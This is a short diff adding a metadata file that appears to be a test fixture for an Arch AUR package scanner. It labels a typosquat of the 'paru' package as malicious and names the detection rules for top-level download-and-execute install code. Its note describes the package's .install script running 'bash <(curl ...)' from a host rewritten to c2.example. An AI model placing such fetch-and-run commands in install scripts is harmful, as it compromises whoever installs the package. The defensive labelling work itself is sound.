@@ -1,0 +1,6 @@
+min_tier=malicious
+required=IS-SA-SUBST-DOWNLOAD-EXEC,IS-P-INSTALL-TOPLEVEL-CODE
+incident=hellscripter typosquats (paru)
+date=2025-12-12
+source=docs/research/aur-incidents-2026.md
+note=real revision 06635c5a37 of the deleted AUR package 'apru' from the archlinux/aur mirror: a paru typosquat whose .install runs bash <(curl web.archive.org/...gitflic.ru/hellscripter...) at top level; one of 400 such packages. The payload URL is rewritten to c2.example.
